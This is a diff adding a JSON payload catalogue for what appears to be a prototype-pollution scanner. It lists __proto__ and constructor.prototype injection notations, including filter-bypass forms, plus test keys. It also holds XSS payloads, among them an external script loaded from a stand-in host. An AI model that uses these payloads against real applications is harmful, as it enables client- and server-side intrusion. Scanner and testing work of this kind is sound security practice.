@@ -1,0 +1,132 @@
+{
+  "notations": [
+    {
+      "id": "bracket_proto",
+      "template": "__proto__[{key}]",
+      "description": "Bracket notation via __proto__ — most widely supported",
+      "url_encoded": "%5F%5Fproto%5F%5F%5B{key}%5D",
+      "common": true
+    },
+    {
+      "id": "dot_proto",
+      "template": "__proto__.{key}",
+      "description": "Dot notation via __proto__",
+      "url_encoded": "%5F%5Fproto%5F%5F.{key}",
+      "common": true
+    },
+    {
+      "id": "bracket_constructor",
+      "template": "constructor[prototype][{key}]",
+      "description": "Bracket notation via constructor.prototype — bypasses some __proto__ filters",
+      "url_encoded": "constructor%5Bprototype%5D%5B{key}%5D",
+      "common": true
+    },
+    {
+      "id": "dot_constructor",
+      "template": "constructor.prototype.{key}",
+      "description": "Dot notation via constructor.prototype",
+      "url_encoded": "constructor.prototype.{key}",
+      "common": true
+    },
+    {
+      "id": "hash_bracket",
+      "template": "#__proto__[{key}]",
+      "description": "Hash-based bracket notation — targets hash-routing parsers",
+      "url_encoded": "#%5F%5Fproto%5F%5F%5B{key}%5D",
+      "common": false,
+      "requires_hash_router": true
+    },
+    {
+      "id": "hash_dot",
+      "template": "#__proto__.{key}",
+      "description": "Hash-based dot notation",
+      "url_encoded": "#%5F%5Fproto%5F%5F.{key}",
+      "common": false,
+      "requires_hash_router": true
+    },
+    {
+      "id": "numeric_bracket",
+      "template": "__proto__[{num}]",
+      "description": "Numeric index pollution — affects Array.prototype in some parsers",
+      "url_encoded": "%5F%5Fproto%5F%5F%5B{num}%5D",
+      "common": false,
+      "test_indices": [0, 1, 4, 123]
+    },
+    {
+      "id": "nested_bracket",
+      "template": "{key1}[__proto__][{key2}]",
+      "description": "Nested bracket with proto in middle position",
+      "url_encoded": "{key1}%5B%5F%5Fproto%5F%5F%5D%5B{key2}%5D",
+      "common": false
+    },
+    {
+      "id": "json_body",
+      "template": "{\"__proto__\": {\"{key}\": \"{value}\"}}",
+      "description": "JSON body prototype pollution — targets server-side Node.js apps",
+      "vector": "post_body",
+      "common": true
+    },
+    {
+      "id": "json_constructor",
+      "template": "{\"constructor\": {\"prototype\": {\"{key}\": \"{value}\"}}}",
+      "description": "JSON body constructor.prototype pollution",
+      "vector": "post_body",
+      "common": true
+    }
+  ],
+  "test_keys": [
+    "pptest",
+    "polluted",
+    "test",
+    "canary",
+    "debug",
+    "toString",
+    "valueOf",
+    "hasOwnProperty"
+  ],
+  "sentinel_template": "pp_{random8}",
+  "xss_payloads": [
+    {
+      "id": "img_onerror",
+      "value": "<img/src/onerror=alert(1)>",
+      "context": "innerHTML",
+      "encoded": "%3Cimg%2Fsrc%2Fonerror%3Dalert(1)%3E"
+    },
+    {
+      "id": "svg_onload",
+      "value": "<svg/onload=alert(1)>",
+      "context": "innerHTML",
+      "encoded": "%3Csvg%2Fonload%3Dalert(1)%3E"
+    },
+    {
+      "id": "javascript_uri",
+      "value": "javascript:alert(1)",
+      "context": "href/src",
+      "encoded": "javascript%3Aalert(1)"
+    },
+    {
+      "id": "data_uri",
+      "value": "data:,alert(1)//",
+      "context": "script src",
+      "encoded": "data%3A%2Calert(1)%2F%2F"
+    },
+    {
+      "id": "data_html",
+      "value": "data:text/html,<script>alert(1)</script>",
+      "context": "iframe src",
+      "encoded": "data%3Atext%2Fhtml%2C%3Cscript%3Ealert(1)%3C%2Fscript%3E"
+    },
+    {
+      "id": "unicode_script",
+      "value": "\u2028\u2029alert(1)",
+      "context": "sourceURL template",
+      "encoded": "%E2%80%A8%E2%80%A9alert(1)"
+    },
+    {
+      "id": "external_script",
+      "value": "//moppscan.test/xss.js",
+      "context": "script src injection",
+      "encoded": "%2F%2Fmoppscan.test%2Fxss.js"
+    }
+  ]
+}
